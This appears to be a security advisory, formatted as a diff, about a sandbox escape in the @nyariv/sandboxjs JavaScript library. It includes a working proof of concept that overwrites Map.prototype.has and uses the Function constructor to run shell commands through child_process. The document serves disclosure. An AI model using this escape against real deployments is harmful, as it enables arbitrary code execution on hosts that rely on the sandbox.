@@ -1,0 +1,52 @@
+@nyariv/sandboxjs has a Sandbox Escape vulnerability
+
+### Summary
+
+As `Map` is in `SAFE_PROTOYPES`, it's prototype can be obtained via `Map.prototype`. By overwriting `Map.prototype.has` the sandbox can be escaped.
+
+### Details
+
+This is effectively equivalent to CVE-2026-25142, but without `__lookupGetter__`  (`let` was used during testing), it turns out the `let` implementation is bugged:
+
+```js
+let a = Map.prototype;
+console.log(a) // undefined
+```
+
+```js
+const a = Map.prototype;
+console.log(a) // Object [Map] {}
+```
+
+```js
+let a = 123;
+console.log(a) // 123
+```
+
+```js
+const a = 123;
+console.log(a) // 123
+``` 
+
+### PoC
+
+```js
+const s = require("@nyariv/sandboxjs").default;
+const sb = new s();
+
+payload = `
+const m = Map.prototype;
+m.has = isFinite;
+
+console.log(
+  isFinite.constructor(
+    "return process.getBuiltinModule('child_process').execSync('ls -lah').toString()",
+  )(),
+);`;
+
+sb.compile(payload)().run();
+```
+
+### Impact
+
+Able to set `Map.prototype.has` -> RCE
